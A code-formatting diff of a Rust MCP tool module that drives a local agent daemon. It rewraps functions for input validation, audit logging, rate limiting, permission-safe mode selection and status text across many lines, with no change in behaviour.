@@ -106,10 +106,21 @@ const DEFAULT_ALIASES: &str = "qwen -> lucinacode";
 /// choice, and the local Qwen lane (one run at a time). A paid lane is never offered.
 const WORK_LANES: [&str; 3] = ["qoder", "auto", "qwen"];
 /// The project groups `project_create` may start a project in (agentd's allowlist).
-const PROJECT_GROUPS: [&str; 9] = ["Personal", "Work", "University", "AI", "Homelab", "Startup", "Lucina", "Games", "Commissioned"];
+const PROJECT_GROUPS: [&str; 9] = [
+    "Personal",
+    "Work",
+    "University",
+    "AI",
+    "Homelab",
+    "Startup",
+    "Lucina",
+    "Games",
+    "Commissioned",
+];
 
 const PHASE5: &str = "Terminals and workspace scripts arrive with Lucina Agents phase 5; this tool is not available yet.";
-const PHASE6_SCHEDULES: &str = "Agent schedules arrive with Lucina Agents phase 6; this tool is not available yet.";
+const PHASE6_SCHEDULES: &str =
+    "Agent schedules arrive with Lucina Agents phase 6; this tool is not available yet.";
 
 // -- arguments ------------------------------------------------------------------
 
@@ -632,7 +643,10 @@ impl RunLog {
     pub fn reserve(&self, token: &str, per_hour: usize) -> bool {
         let mut m = self.0.lock().unwrap_or_else(|p| p.into_inner());
         let q = m.entry(token.to_owned()).or_default();
-        while q.front().is_some_and(|t| t.elapsed() >= Duration::from_secs(3600)) {
+        while q
+            .front()
+            .is_some_and(|t| t.elapsed() >= Duration::from_secs(3600))
+        {
             q.pop_front();
         }
         if q.len() >= per_hour {
@@ -667,7 +681,13 @@ impl Outcome {
 
 /// Appends one line to `agents-audit.jsonl` (0600) and logs it on
 /// `secretary_mcp::audit`. Best effort: a failed write never fails the call.
-pub fn audit(dir: &Path, tool: &str, c: &Caller, args: &JsonObject, result: Result<Option<&str>, &str>) {
+pub fn audit(
+    dir: &Path,
+    tool: &str,
+    c: &Caller,
+    args: &JsonObject,
+    result: Result<Option<&str>, &str>,
+) {
     let prompt = args.get("prompt").and_then(Value::as_str);
     let target = match result {
         Ok(Some(t)) => Some(t.to_owned()),
@@ -692,7 +712,11 @@ pub fn audit(dir: &Path, tool: &str, c: &Caller, args: &JsonObject, result: Resu
     tracing::info!(target: "secretary_mcp::audit", event = "agents_call", tool, caller = %c.name, id = %c.id, ok = result.is_ok());
     let write = || -> std::io::Result<()> {
         crate::store::ensure_dir(dir)?;
-        let mut f = OpenOptions::new().create(true).append(true).mode(0o600).open(dir.join(AUDIT_FILE))?;
+        let mut f = OpenOptions::new()
+            .create(true)
+            .append(true)
+            .mode(0o600)
+            .open(dir.join(AUDIT_FILE))?;
         let mut s = line.to_string();
         s.push('\n');
         f.write_all(s.as_bytes())
@@ -709,11 +733,14 @@ fn bad(msg: impl Into<String>) -> ToolError {
 }
 
 fn parse<T: serde::de::DeserializeOwned>(args: &JsonObject) -> Result<T, ToolError> {
-    serde_json::from_value(Value::Object(args.clone())).map_err(|e| bad(format!("Invalid arguments: {e}")))
+    serde_json::from_value(Value::Object(args.clone()))
+        .map_err(|e| bad(format!("Invalid arguments: {e}")))
 }
 
 fn word(s: &str, max: usize, extra: &[u8]) -> bool {
-    (1..=max).contains(&s.len()) && s.bytes().all(|b| b.is_ascii_alphanumeric() || extra.contains(&b))
+    (1..=max).contains(&s.len())
+        && s.bytes()
+            .all(|b| b.is_ascii_alphanumeric() || extra.contains(&b))
 }
 
 fn agent_ref(s: &str) -> Result<&str, ToolError> {
@@ -721,7 +748,9 @@ fn agent_ref(s: &str) -> Result<&str, ToolError> {
     if word(s, 64, b"-") {
         Ok(s)
     } else {
-        Err(bad("`agent_id` is an agent id (or a unique prefix) from agents_list"))
+        Err(bad(
+            "`agent_id` is an agent id (or a unique prefix) from agents_list",
+        ))
     }
 }
 
@@ -730,7 +759,9 @@ fn terminal_ref(s: &str) -> Result<&str, ToolError> {
     if word(s, 64, b"-_") {
         Ok(s)
     } else {
-        Err(bad("`terminal_id` is a terminal id (term_…) from terminal_list"))
+        Err(bad(
+            "`terminal_id` is a terminal id (term_…) from terminal_list",
+        ))
     }
 }
 
@@ -753,7 +784,12 @@ fn no_terminals(e: BackendError, found: &[&str]) -> ToolError {
 }
 
 fn terminal_line(t: &Value) -> String {
-    let mut out = format!("- {} · {} · {}", str_of(t, "id"), str_of(t, "name"), str_of(t, "status"));
+    let mut out = format!(
+        "- {} · {} · {}",
+        str_of(t, "id"),
+        str_of(t, "name"),
+        str_of(t, "status")
+    );
     if let Some(code) = t["exitCode"].as_i64() {
         out.push_str(&format!(" (exit {code})"));
     }
@@ -761,12 +797,21 @@ fn terminal_line(t: &Value) -> String {
     if let Some(s) = t["scriptName"].as_str() {
         out.push_str(&format!(" · script {s}"));
     } else if let Some(a) = t["agentId"].as_str() {
-        out.push_str(&format!(" · agent {}", a.chars().take(8).collect::<String>()));
+        out.push_str(&format!(
+            " · agent {}",
+            a.chars().take(8).collect::<String>()
+        ));
     }
     if let Some(a) = t["activity"].as_str() {
         out.push_str(&format!(" · {a}"));
     }
-    let ports: Vec<String> = t["ports"].as_array().into_iter().flatten().filter_map(|p| p["port"].as_u64()).map(|p| p.to_string()).collect();
+    let ports: Vec<String> = t["ports"]
+        .as_array()
+        .into_iter()
+        .flatten()
+        .filter_map(|p| p["port"].as_u64())
+        .map(|p| p.to_string())
+        .collect();
     if !ports.is_empty() {
         out.push_str(&format!(" · listening on {}", ports.join(", ")));
     }
@@ -774,7 +819,12 @@ fn terminal_line(t: &Value) -> String {
 }
 
 fn script_line(x: &Value) -> String {
-    let mut out = format!("- {} · {} · {}", str_of(x, "scriptName"), str_of(x, "type"), str_of(x, "lifecycle"));
+    let mut out = format!(
+        "- {} · {} · {}",
+        str_of(x, "scriptName"),
+        str_of(x, "type"),
+        str_of(x, "lifecycle")
+    );
     if let Some(p) = x["port"].as_u64() {
         out.push_str(&format!(" · port {p}"));
     }
@@ -798,7 +848,9 @@ fn workspace_ref(s: &str) -> Result<&str, ToolError> {
     if word(s, 64, b"-_") {
         Ok(s)
     } else {
-        Err(bad("`workspace_id` is a workspace id (wks_…) from workspaces_list or workspace_create"))
+        Err(bad(
+            "`workspace_id` is a workspace id (wks_…) from workspaces_list or workspace_create",
+        ))
     }
 }
 
@@ -814,14 +866,19 @@ fn text(field: &str, s: &str, max: usize) -> Result<String, ToolError> {
 }
 
 fn opt_text(field: &str, s: Option<&str>, max: usize) -> Result<Option<String>, ToolError> {
-    s.map(str::trim).filter(|s| !s.is_empty()).map(|s| text(field, s, max)).transpose()
+    s.map(str::trim)
+        .filter(|s| !s.is_empty())
+        .map(|s| text(field, s, max))
+        .transpose()
 }
 
 /// A work run's id (`la-r023-ids-writer`, as `lane` spells it).
 fn work_ref(s: &str) -> Result<String, ToolError> {
     let s = s.trim();
     if !word(s, 80, b"-_.:") {
-        return Err(bad("`job_id` is a work run id (la-r…) from work_start or work_list"));
+        return Err(bad(
+            "`job_id` is a work run id (la-r…) from work_start or work_list",
+        ));
     }
     Ok(s.to_owned())
 }
@@ -829,8 +886,11 @@ fn work_ref(s: &str) -> Result<String, ToolError> {
 /// An absolute path on nezopt without `..`.
 fn abs_path(field: &str, s: &str) -> Result<String, ToolError> {
     let s = s.trim();
-    if !s.starts_with('/') || s.len() > 1024 || s.contains('\0') || s.split('/').any(|p| p == "..") {
-        return Err(bad(format!("`{field}` must be an absolute path on nezopt, without ..")));
+    if !s.starts_with('/') || s.len() > 1024 || s.contains('\0') || s.split('/').any(|p| p == "..")
+    {
+        return Err(bad(format!(
+            "`{field}` must be an absolute path on nezopt, without .."
+        )));
     }
     Ok(s.to_owned())
 }
@@ -861,7 +921,10 @@ fn provider_id(s: &str) -> Result<&str, ToolError> {
 /// it, the free Qoder first with the local Qwen as the fallback), `"qwen"` as the alias
 /// for that local Qwen, and anything else [`provider_id`] checks against the daemon.
 fn run_provider(asked: Option<&str>) -> Result<String, ToolError> {
-    let s = asked.map(str::trim).filter(|s| !s.is_empty()).unwrap_or(AUTO_PROVIDER);
+    let s = asked
+        .map(str::trim)
+        .filter(|s| !s.is_empty())
+        .unwrap_or(AUTO_PROVIDER);
     if s == AUTO_PROVIDER {
         return Ok(AUTO_PROVIDER.to_owned());
     }
@@ -874,7 +937,10 @@ fn run_provider(asked: Option<&str>) -> Result<String, ToolError> {
 /// The lane `work_start` runs on (default the free qoder lane). Only the free lanes:
 /// a paid one is refused here as agentd refuses it.
 fn work_lane(asked: Option<&str>) -> Result<String, ToolError> {
-    let s = asked.map(str::trim).filter(|s| !s.is_empty()).unwrap_or("qoder");
+    let s = asked
+        .map(str::trim)
+        .filter(|s| !s.is_empty())
+        .unwrap_or("qoder");
     match WORK_LANES.iter().find(|l| l.eq_ignore_ascii_case(s)) {
         Some(l) => Ok((*l).to_owned()),
         None => Err(bad(format!(
@@ -886,15 +952,24 @@ fn work_lane(asked: Option<&str>) -> Result<String, ToolError> {
 
 /// The project group `project_create` starts a project in (default Personal).
 fn project_group(asked: Option<&str>) -> Result<String, ToolError> {
-    let s = asked.map(str::trim).filter(|s| !s.is_empty()).unwrap_or("Personal");
+    let s = asked
+        .map(str::trim)
+        .filter(|s| !s.is_empty())
+        .unwrap_or("Personal");
     match PROJECT_GROUPS.iter().find(|g| g.eq_ignore_ascii_case(s)) {
         Some(g) => Ok((*g).to_owned()),
-        None => Err(bad(format!("`group` is one of: {}.", PROJECT_GROUPS.join(", ")))),
+        None => Err(bad(format!(
+            "`group` is one of: {}.",
+            PROJECT_GROUPS.join(", ")
+        ))),
     }
 }
 
 /// The caller's labels, checked, plus the ones only this module sets.
-fn run_labels(c: &Caller, extra: Option<BTreeMap<String, String>>) -> Result<BTreeMap<String, String>, ToolError> {
+fn run_labels(
+    c: &Caller,
+    extra: Option<BTreeMap<String, String>>,
+) -> Result<BTreeMap<String, String>, ToolError> {
     let extra = extra.unwrap_or_default();
     if extra.len() > 8 {
         return Err(bad("at most 8 labels"));
@@ -934,7 +1009,12 @@ fn pick_mode(provider: &Value, asked: Option<&str>) -> Result<Option<String>, To
     let modes = provider["modes"].as_array().cloned().unwrap_or_default();
     let safe = |m: &Value| m["colorTier"].as_str() != Some("dangerous");
     let safe_ids = || {
-        modes.iter().filter(|m| safe(m)).filter_map(|m| m["id"].as_str()).collect::<Vec<_>>().join(", ")
+        modes
+            .iter()
+            .filter(|m| safe(m))
+            .filter_map(|m| m["id"].as_str())
+            .collect::<Vec<_>>()
+            .join(", ")
     };
     if let Some(a) = asked {
         let Some(m) = modes.iter().find(|m| m["id"].as_str() == Some(a)) else {
@@ -963,7 +1043,11 @@ fn pick_mode(provider: &Value, asked: Option<&str>) -> Result<Option<String>, To
         .or_else(|| modes.iter().find(|m| safe(m)))
         .and_then(|m| m["id"].as_str())
         .map(|m| Some(m.to_owned()))
-        .ok_or_else(|| bad(format!("{id} has no mode that keeps permission prompts, so it can't run from the MCP.")))
+        .ok_or_else(|| {
+            bad(format!(
+                "{id} has no mode that keeps permission prompts, so it can't run from the MCP."
+            ))
+        })
 }
 
 /// May this caller change or remove `schedule`? Only its own (fail closed). agentd
@@ -980,17 +1064,27 @@ fn cadence_text(s: &Value) -> Option<String> {
             Some(tz) => format!("{} ({tz})", str_of(c, "expression")),
             None => str_of(c, "expression").to_owned(),
         }),
-        "every" => Some(format!("every {} min", c["everyMs"].as_u64().unwrap_or(0) / 60_000)),
+        "every" => Some(format!(
+            "every {} min",
+            c["everyMs"].as_u64().unwrap_or(0) / 60_000
+        )),
         _ => None,
     }
 }
 
 /// One `schedules_list` line.
 fn schedule_line(c: &Caller, s: &Value) -> String {
-    let mine = if may_change_schedule(c, s) { " (yours)" } else { "" };
+    let mine = if may_change_schedule(c, s) {
+        " (yours)"
+    } else {
+        ""
+    };
     let target = match s["target"]["type"].as_str() {
         Some("agent") => "heartbeat".to_owned(),
-        _ => s["target"]["config"]["provider"].as_str().unwrap_or("agent").to_owned(),
+        _ => s["target"]["config"]["provider"]
+            .as_str()
+            .unwrap_or("agent")
+            .to_owned(),
     };
     format!(
         "- {} · {} · {} · {} · next {} · {}{mine}",
@@ -999,7 +1093,13 @@ fn schedule_line(c: &Caller, s: &Value) -> String {
         target,
         str_of(s, "status"),
         s["nextRunAt"].as_str().unwrap_or("-"),
-        s["name"].as_str().or_else(|| s["prompt"].as_str()).unwrap_or("").chars().take(120).collect::<String>()
+        s["name"]
+            .as_str()
+            .or_else(|| s["prompt"].as_str())
+            .unwrap_or("")
+            .chars()
+            .take(120)
+            .collect::<String>()
     )
 }
 
@@ -1022,7 +1122,11 @@ fn clip_tail(s: &str, max: usize) -> String {
     if n <= max {
         return s.to_owned();
     }
-    format!("[… {} earlier characters cut]\n{}", n - max, s.chars().skip(n - max).collect::<String>())
+    format!(
+        "[… {} earlier characters cut]\n{}",
+        n - max,
+        s.chars().skip(n - max).collect::<String>()
+    )
 }
 
 fn str_of<'a>(v: &'a Value, k: &str) -> &'a str {
@@ -1030,7 +1134,10 @@ fn str_of<'a>(v: &'a Value, k: &str) -> &'a str {
 }
 
 fn short(v: &Value) -> String {
-    v["shortId"].as_str().map(str::to_owned).unwrap_or_else(|| str_of(v, "id").chars().take(8).collect())
+    v["shortId"]
+        .as_str()
+        .map(str::to_owned)
+        .unwrap_or_else(|| str_of(v, "id").chars().take(8).collect())
 }
 
 fn provider_model(v: &Value) -> String {
@@ -1066,9 +1173,11 @@ fn first_str(v: &Value, paths: &[&str]) -> String {
 /// Where a run sits in agentd's queue: its `queuePosition`, or the label agentd
 /// spells the same thing with.
 fn queue_position(v: &Value) -> Option<u64> {
-    v["queuePosition"]
-        .as_u64()
-        .or_else(|| v["labels"][LABEL_QUEUE_POSITION].as_str().and_then(|s| s.parse().ok()))
+    v["queuePosition"].as_u64().or_else(|| {
+        v["labels"][LABEL_QUEUE_POSITION]
+            .as_str()
+            .and_then(|s| s.parse().ok())
+    })
 }
 
 /// What agentd's own labels say about a run: queued (with its position), fallen back
@@ -1104,13 +1213,20 @@ fn item_line(v: &Value) -> String {
         out.push_str(&format!(" ({b})"));
     }
     if v["requiresAttention"] == true {
-        out.push_str(&format!(", needs attention: {}", v["attentionReason"].as_str().unwrap_or("yes")));
+        out.push_str(&format!(
+            ", needs attention: {}",
+            v["attentionReason"].as_str().unwrap_or("yes")
+        ));
     }
     let notes = label_notes(v);
     if !notes.is_empty() {
         out.push_str(&format!(" · {}", notes.join(" · ")));
     }
-    out.push_str(&format!(" · {} · updated {}", str_of(v, "cwd"), str_of(v, "updatedAt")));
+    out.push_str(&format!(
+        " · {} · updated {}",
+        str_of(v, "cwd"),
+        str_of(v, "updatedAt")
+    ));
     if let Some(c) = v["labels"][LABEL_CALLER].as_str() {
         out.push_str(&format!(" · started by {c} (MCP)"));
     }
@@ -1119,7 +1235,10 @@ fn item_line(v: &Value) -> String {
 }
 
 fn permission_line(p: &Value) -> String {
-    let what = p["title"].as_str().or_else(|| p["name"].as_str()).unwrap_or("permission");
+    let what = p["title"]
+        .as_str()
+        .or_else(|| p["name"].as_str())
+        .unwrap_or("permission");
     let mut out = format!("- {} · {what}", str_of(p, "id"));
     if let Some(d) = p["description"].as_str().filter(|d| !d.is_empty()) {
         out.push_str(&format!(": {}", d.chars().take(300).collect::<String>()));
@@ -1142,16 +1261,32 @@ fn gate_line(g: &Value) -> Option<String> {
     if !g.is_object() {
         return None;
     }
-    let verdict = g["verdict"].as_str().or_else(|| g["status"].as_str()).unwrap_or("done");
-    let reason = g["reason"].as_str().or_else(|| g["summary"].as_str()).unwrap_or("");
-    Some(format!("Finished-run gate: {verdict}{}", if reason.is_empty() { String::new() } else { format!(" ({reason})") }))
+    let verdict = g["verdict"]
+        .as_str()
+        .or_else(|| g["status"].as_str())
+        .unwrap_or("done");
+    let reason = g["reason"]
+        .as_str()
+        .or_else(|| g["summary"].as_str())
+        .unwrap_or("");
+    Some(format!(
+        "Finished-run gate: {verdict}{}",
+        if reason.is_empty() {
+            String::new()
+        } else {
+            format!(" ({reason})")
+        }
+    ))
 }
 
 /// `/wait`'s result (`{status, error, lastMessage, final}`) in words.
 fn wait_text(v: &Value, waited: u64) -> String {
     let snap = &v["final"];
     let id = str_of(snap, "id");
-    let last = v["lastMessage"].as_str().map(str::trim).filter(|m| !m.is_empty());
+    let last = v["lastMessage"]
+        .as_str()
+        .map(str::trim)
+        .filter(|m| !m.is_empty());
     let mut out = match str_of(v, "status") {
         "idle" => "It finished its turn and is idle.".to_owned(),
         "error" => format!("It stopped with an error: {}", v["error"].as_str().unwrap_or("unknown error")),
@@ -1201,29 +1336,46 @@ fn snapshot_text(v: &Value) -> String {
     if let Some(m) = v["currentModeId"].as_str() {
         out.push_str(&format!("mode: {m}\n"));
     }
-    out.push_str(&format!("created: {} · updated: {}\n", str_of(v, "createdAt"), str_of(v, "updatedAt")));
+    out.push_str(&format!(
+        "created: {} · updated: {}\n",
+        str_of(v, "createdAt"),
+        str_of(v, "updatedAt")
+    ));
     if let Some(a) = v["archivedAt"].as_str() {
         out.push_str(&format!("archived: {a}\n"));
     }
     if v["requiresAttention"] == true {
-        out.push_str(&format!("needs attention: {}\n", v["attentionReason"].as_str().unwrap_or("yes")));
+        out.push_str(&format!(
+            "needs attention: {}\n",
+            v["attentionReason"].as_str().unwrap_or("yes")
+        ));
     }
     if let Some(e) = v["lastError"].as_str() {
         out.push_str(&format!("last error: {e}\n"));
     }
     if let Some(u) = v["lastUsage"].as_object() {
         let n = |k: &str| u.get(k).and_then(Value::as_u64).unwrap_or(0);
-        out.push_str(&format!("last turn: {} input / {} output tokens\n", n("inputTokens"), n("outputTokens")));
+        out.push_str(&format!(
+            "last turn: {} input / {} output tokens\n",
+            n("inputTokens"),
+            n("outputTokens")
+        ));
     }
     if let Some(g) = gate_line(&v["gate"]) {
         out.push_str(&g);
         out.push('\n');
     }
     if let Some(labels) = v["labels"].as_object().filter(|l| !l.is_empty()) {
-        let l: Vec<String> = labels.iter().map(|(k, v)| format!("{k}={}", v.as_str().unwrap_or(""))).collect();
+        let l: Vec<String> = labels
+            .iter()
+            .map(|(k, v)| format!("{k}={}", v.as_str().unwrap_or("")))
+            .collect();
         out.push_str(&format!("labels: {}\n", l.join(", ")));
     }
-    let pending = v["pendingPermissions"].as_array().cloned().unwrap_or_default();
+    let pending = v["pendingPermissions"]
+        .as_array()
+        .cloned()
+        .unwrap_or_default();
     if !pending.is_empty() {
         out.push_str("pending permissions:\n");
         for p in &pending {
@@ -1240,7 +1392,10 @@ fn workspace_line(w: &Value) -> String {
     let mut out = format!(
         "- {} · {} · project {} · ",
         str_of(w, "workspaceId"),
-        w["name"].as_str().or_else(|| w["title"].as_str()).unwrap_or("(untitled)"),
+        w["name"]
+            .as_str()
+            .or_else(|| w["title"].as_str())
+            .unwrap_or("(untitled)"),
         str_of(w, "projectDisplayName"),
     );
     match w["branch"].as_str() {
@@ -1270,7 +1425,11 @@ fn diff_text(v: &Value, mode: &str, only: Option<&str>) -> String {
         .collect();
     let adds: u64 = files.iter().filter_map(|f| f["additions"].as_u64()).sum();
     let dels: u64 = files.iter().filter_map(|f| f["deletions"].as_u64()).sum();
-    let mut out = format!("{} file(s) changed, +{adds} -{dels} ({mode}) in {}\n", files.len(), str_of(v, "cwd"));
+    let mut out = format!(
+        "{} file(s) changed, +{adds} -{dels} ({mode}) in {}\n",
+        files.len(),
+        str_of(v, "cwd")
+    );
     if v["diffTooLarge"] == true {
         out.push_str("The diff is too large to show in full.\n");
     }
@@ -1310,13 +1469,22 @@ fn diff_text(v: &Value, mode: &str, only: Option<&str>) -> String {
 
 /// The activity log (`lagent logs`): Paseo's curator over the projected timeline.
 pub fn logs_text(timeline: &Value, tail: usize) -> Result<String, ToolError> {
-    let rows: Vec<TimelineRow> = serde_json::from_value(timeline["rows"].clone())
-        .map_err(|e| bad(format!("Lucina Agents sent a timeline this tool can't read ({e})")))?;
+    let rows: Vec<TimelineRow> = serde_json::from_value(timeline["rows"].clone()).map_err(|e| {
+        bad(format!(
+            "Lucina Agents sent a timeline this tool can't read ({e})"
+        ))
+    })?;
     let items: Vec<_> = project_rows(&rows).into_iter().map(|e| e.item).collect();
     if items.is_empty() {
         return Ok("(nothing in the log yet)".to_owned());
     }
-    let text = curate_activity(&items, &CurateOptions { max_items: tail, ..CurateOptions::default() });
+    let text = curate_activity(
+        &items,
+        &CurateOptions {
+            max_items: tail,
+            ..CurateOptions::default()
+        },
+    );
     Ok(clip_tail(&text, MAX_TEXT))
 }
 
@@ -1365,18 +1533,30 @@ fn catalog_id(s: &str) -> Result<&str, ToolError> {
     if word(s, 80, b"-_.@") {
         Ok(s)
     } else {
-        Err(bad("`id` is a catalog component id, e.g. pokoin-db-writer or pi-home"))
+        Err(bad(
+            "`id` is a catalog component id, e.g. pokoin-db-writer or pi-home",
+        ))
     }
 }
 
 fn join_ids(v: &Value) -> String {
-    v.as_array().into_iter().flatten().filter_map(|x| x.as_str()).collect::<Vec<_>>().join(", ")
+    v.as_array()
+        .into_iter()
+        .flatten()
+        .filter_map(|x| x.as_str())
+        .collect::<Vec<_>>()
+        .join(", ")
 }
 
 fn finding_lines(findings: &Value) -> String {
     let mut out = String::new();
     for f in findings.as_array().into_iter().flatten() {
-        out.push_str(&format!("  - {} {}: {}\n", str_of(f, "level"), str_of(f, "what"), str_of(f, "detail")));
+        out.push_str(&format!(
+            "  - {} {}: {}\n",
+            str_of(f, "level"),
+            str_of(f, "what"),
+            str_of(f, "detail")
+        ));
     }
     out
 }
@@ -1395,8 +1575,17 @@ fn component_text(c: &Value) -> String {
         st["effective"].as_str().unwrap_or("unknown"),
     );
     if st.is_object() {
-        out.push_str(&format!(" (own check {}, since {})", str_of(st, "level"), str_of(st, "since")));
-        let by: Vec<&str> = st["impacted_by"].as_array().into_iter().flatten().filter_map(|x| x.as_str()).collect();
+        out.push_str(&format!(
+            " (own check {}, since {})",
+            str_of(st, "level"),
+            str_of(st, "since")
+        ));
+        let by: Vec<&str> = st["impacted_by"]
+            .as_array()
+            .into_iter()
+            .flatten()
+            .filter_map(|x| x.as_str())
+            .collect();
         if !by.is_empty() {
             out.push_str(&format!(", because of {}", by.join(" ← ")));
         }
@@ -1406,7 +1595,14 @@ fn component_text(c: &Value) -> String {
         out.push_str(&format!("{d}\n"));
     }
     out.push_str(&finding_lines(&st["findings"]));
-    for (label, key) in [("Units", "units"), ("Containers", "containers"), ("k8s", "k8s"), ("Serves", "serves"), ("Needs", "depends_on"), ("Uses", "soft_depends_on")] {
+    for (label, key) in [
+        ("Units", "units"),
+        ("Containers", "containers"),
+        ("k8s", "k8s"),
+        ("Serves", "serves"),
+        ("Needs", "depends_on"),
+        ("Uses", "soft_depends_on"),
+    ] {
         let v = join_ids(&c[key]);
         if !v.is_empty() {
             out.push_str(&format!("{label}: {v}\n"));
@@ -1415,13 +1611,23 @@ fn component_text(c: &Value) -> String {
     for g in c["depends_on_any"].as_array().into_iter().flatten() {
         out.push_str(&format!("Needs one of: {}\n", join_ids(g)));
     }
-    let deps: Vec<String> =
-        c["dependents"].as_array().into_iter().flatten().map(|d| format!("{} ({})", str_of(d, "id"), str_of(d, "how"))).collect();
+    let deps: Vec<String> = c["dependents"]
+        .as_array()
+        .into_iter()
+        .flatten()
+        .map(|d| format!("{} ({})", str_of(d, "id"), str_of(d, "how")))
+        .collect();
     if !deps.is_empty() {
         out.push_str(&format!("Needed by: {}\n", deps.join(", ")));
     }
     if let Some(r) = c["repo"].as_str() {
-        out.push_str(&format!("Repo: {r}{}\n", c["branch"].as_str().map(|b| format!(", line {b}")).unwrap_or_default()));
+        out.push_str(&format!(
+            "Repo: {r}{}\n",
+            c["branch"]
+                .as_str()
+                .map(|b| format!(", line {b}"))
+                .unwrap_or_default()
+        ));
     }
     if let Some(p) = c["path"].as_str() {
         out.push_str(&format!("Path: {p}\n"));
@@ -1429,9 +1635,18 @@ fn component_text(c: &Value) -> String {
     let d = &c["deploy"];
     if d.is_object() {
         let commit: String = str_of(d, "commit").chars().take(10).collect();
-        out.push_str(&format!("Last deploy: {} {commit} \"{}\" ({})\n", str_of(d, "target"), str_of(d, "subject"), str_of(d, "recorded")));
+        out.push_str(&format!(
+            "Last deploy: {} {commit} \"{}\" ({})\n",
+            str_of(d, "target"),
+            str_of(d, "subject"),
+            str_of(d, "recorded")
+        ));
     }
-    for (label, key) in [("Logs", "logs"), ("Restart", "restart"), ("Rollback", "rollback")] {
+    for (label, key) in [
+        ("Logs", "logs"),
+        ("Restart", "restart"),
+        ("Rollback", "rollback"),
+    ] {
         if let Some(v) = c[key].as_str() {
             out.push_str(&format!("{label}: {v}\n"));
         }
@@ -1444,12 +1659,21 @@ fn component_text(c: &Value) -> String {
 
 fn impact_line(i: &Value) -> String {
     let serves = join_ids(&i["serves"]);
-    let via: Vec<&str> = i["via"].as_array().into_iter().flatten().filter_map(|x| x.as_str()).collect();
+    let via: Vec<&str> = i["via"]
+        .as_array()
+        .into_iter()
+        .flatten()
+        .filter_map(|x| x.as_str())
+        .collect();
     format!(
         "- {} ({}){} via {}\n",
         str_of(i, "id"),
         str_of(i, "criticality"),
-        if serves.is_empty() { String::new() } else { format!(", serves {serves}") },
+        if serves.is_empty() {
+            String::new()
+        } else {
+            format!(", serves {serves}")
+        },
         via.join(" ← ")
     )
 }
@@ -1461,7 +1685,11 @@ fn impact_text(v: &Value) -> String {
     if broken.is_empty() && degraded.is_empty() {
         return format!("If {down} went down, nothing else in the catalog depends on it.");
     }
-    let mut out = format!("If {down} went down: {} break, {} degrade.\n", broken.len(), degraded.len());
+    let mut out = format!(
+        "If {down} went down: {} break, {} degrade.\n",
+        broken.len(),
+        degraded.len()
+    );
     if !broken.is_empty() {
         out.push_str("Breaks:\n");
         broken.iter().for_each(|i| out.push_str(&impact_line(i)));
@@ -1480,7 +1708,10 @@ fn impact_text(v: &Value) -> String {
 fn status_text(v: &Value) -> String {
     let problems = v["problems"].as_array().cloned().unwrap_or_default();
     if problems.is_empty() {
-        return format!("As of {} everything catalogued is healthy.", str_of(v, "generated_at"));
+        return format!(
+            "As of {} everything catalogued is healthy.",
+            str_of(v, "generated_at")
+        );
     }
     let mut out = format!(
         "As of {} ({} not healthy; drift: {} unknown, {} missing):\n",
@@ -1493,12 +1724,25 @@ fn status_text(v: &Value) -> String {
         let by = join_ids(&p["impacted_by"]);
         let crit = p["criticality"].as_str().unwrap_or("-");
         if by.is_empty() {
-            out.push_str(&format!("- {} {} ({crit})\n", str_of(p, "effective"), str_of(p, "id")));
-            let bad: Vec<Value> =
-                p["findings"].as_array().into_iter().flatten().filter(|f| f["level"] != "ok" && f["level"] != "idle").cloned().collect();
+            out.push_str(&format!(
+                "- {} {} ({crit})\n",
+                str_of(p, "effective"),
+                str_of(p, "id")
+            ));
+            let bad: Vec<Value> = p["findings"]
+                .as_array()
+                .into_iter()
+                .flatten()
+                .filter(|f| f["level"] != "ok" && f["level"] != "idle")
+                .cloned()
+                .collect();
             out.push_str(&finding_lines(&json!(bad)));
         } else {
-            out.push_str(&format!("- {} {} ({crit}), because of {by}\n", str_of(p, "effective"), str_of(p, "id")));
+            out.push_str(&format!(
+                "- {} {} ({crit}), because of {by}\n",
+                str_of(p, "effective"),
+                str_of(p, "id")
+            ));
         }
     }
     out
@@ -1507,12 +1751,26 @@ fn status_text(v: &Value) -> String {
 fn drift_text(v: &Value) -> String {
     let unknown = v["unknown"].as_array().cloned().unwrap_or_default();
     let missing = v["missing"].as_array().cloned().unwrap_or_default();
-    let mut out = format!("Running but not in the catalog: {}. In the catalog but not found: {}.\n", unknown.len(), missing.len());
+    let mut out = format!(
+        "Running but not in the catalog: {}. In the catalog but not found: {}.\n",
+        unknown.len(),
+        missing.len()
+    );
     for i in &unknown {
-        out.push_str(&format!("- unknown {} on {}: {} ({})\n", str_of(i, "kind"), str_of(i, "host"), str_of(i, "item"), str_of(i, "detail")));
+        out.push_str(&format!(
+            "- unknown {} on {}: {} ({})\n",
+            str_of(i, "kind"),
+            str_of(i, "host"),
+            str_of(i, "item"),
+            str_of(i, "detail")
+        ));
     }
     for m in &missing {
-        out.push_str(&format!("- missing {} (component {})\n", str_of(m, "key"), str_of(m, "component")));
+        out.push_str(&format!(
+            "- missing {} (component {})\n",
+            str_of(m, "key"),
+            str_of(m, "component")
+        ));
     }
     let skipped = join_ids(&v["skipped_hosts"]);
     if !skipped.is_empty() {
@@ -1527,7 +1785,9 @@ fn drift_text(v: &Value) -> String {
 fn id_ref(s: &str) -> Result<String, ToolError> {
     let s = s.trim();
     if !word(s, 32, b"-") {
-        return Err(bad("`id` is a ledger id such as TM-C035, TM-R012 or TM-A01 (id_new makes one)"));
+        return Err(bad(
+            "`id` is a ledger id such as TM-C035, TM-R012 or TM-A01 (id_new makes one)",
+        ));
     }
     Ok(s.to_owned())
 }
@@ -1553,7 +1813,12 @@ fn id_line(v: &Value) -> String {
         parts.push(str_of(v, "state").to_owned());
     }
     parts.push(oneline(str_of(v, "title"), 120));
-    for (k, label) in [("lane", "lane"), ("model", "model"), ("branch", "branch"), ("by", "by")] {
+    for (k, label) in [
+        ("lane", "lane"),
+        ("model", "model"),
+        ("branch", "branch"),
+        ("by", "by"),
+    ] {
         if !str_of(v, k).is_empty() {
             parts.push(format!("{label} {}", str_of(v, k)));
         }
@@ -1569,7 +1834,8 @@ fn id_line(v: &Value) -> String {
 fn ids_text(v: &Value) -> String {
     let rows = v["ids"].as_array().cloned().unwrap_or_default();
     if rows.is_empty() {
-        return "No ledger rows match. id_list with no filter lists them all, id_new makes one.".to_owned();
+        return "No ledger rows match. id_list with no filter lists them all, id_new makes one."
+            .to_owned();
     }
     let mut out = format!("{} row(s):\n", rows.len());
     for r in rows.iter().take(120) {
@@ -1577,7 +1843,10 @@ fn ids_text(v: &Value) -> String {
         out.push('\n');
     }
     if rows.len() > 120 {
